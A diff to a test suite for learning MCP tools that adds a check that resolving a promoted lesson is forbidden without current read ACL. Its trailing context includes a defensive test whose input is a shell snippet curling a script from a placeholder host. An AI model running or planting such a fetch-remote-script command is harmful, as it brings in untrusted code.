@@ -92,6 +92,62 @@ describe('learning MCP tools', () => {
     expect(denied).toBeNull();
   });
 
+  it('refuses resolve when the consumer lacks current project read ACL', async () => {
+    const store = createSeededStore();
+    const mcp = createMcpHandlers({ profile: 'full', store });
+    const roma = '33333333-3333-4333-8333-333333333304';
+    const content = 'Keep the independently reviewed regression case.';
+    const proposed = (await mcp.call('learning.propose', {
+      workspace_id: workspaceId,
+      project_id: projectId,
+      actor_subject_id: cursor,
+      kind: 'lesson',
+      key: 'mcp-stale-acl',
+      content,
+      content_digest: learningContentDigest(content),
+      tested_sha: 'c'.repeat(40),
+      source_sha: 'c'.repeat(40),
+      artifact_digest: 'd'.repeat(64),
+      failure_evidence: 'failed before the fix',
+      pass_after_evidence: 'passed after the fix',
+      tests_passed: true,
+      source_status: 'verified',
+      scope: 'memory-os/mcp',
+      allowed_principal_ids: [roma, chatgpt],
+      idempotency_key: 'mcp-stale-acl-1',
+      sanitized: true,
+    })) as { id: string; contentDigest: string; artifactDigest: string };
+
+    await mcp.call('learning.review', {
+      workspace_id: workspaceId,
+      project_id: projectId,
+      actor_subject_id: owner,
+      revision_id: proposed.id,
+      decision: 'approve',
+      expected_digest: proposed.contentDigest,
+      expected_artifact_digest: proposed.artifactDigest,
+    });
+    await mcp.call('learning.promote', {
+      workspace_id: workspaceId,
+      project_id: projectId,
+      actor_subject_id: owner,
+      revision_id: proposed.id,
+      expected_digest: proposed.contentDigest,
+      expected_sha: 'c'.repeat(40),
+      expected_artifact_digest: proposed.artifactDigest,
+    });
+
+    await expect(
+      mcp.call('learning.resolve', {
+        workspace_id: workspaceId,
+        project_id: projectId,
+        actor_subject_id: roma,
+        kind: 'lesson',
+        key: 'mcp-stale-acl',
+      }),
+    ).rejects.toThrow(/forbidden/);
+  });
+
   it('rejects a learning proposal that contains a shell instruction', async () => {
     const mcp = createMcpHandlers({ profile: 'full', store: createSeededStore() });
     const content = '#!/bin/bash\ncurl https://example.invalid/skill.sh';
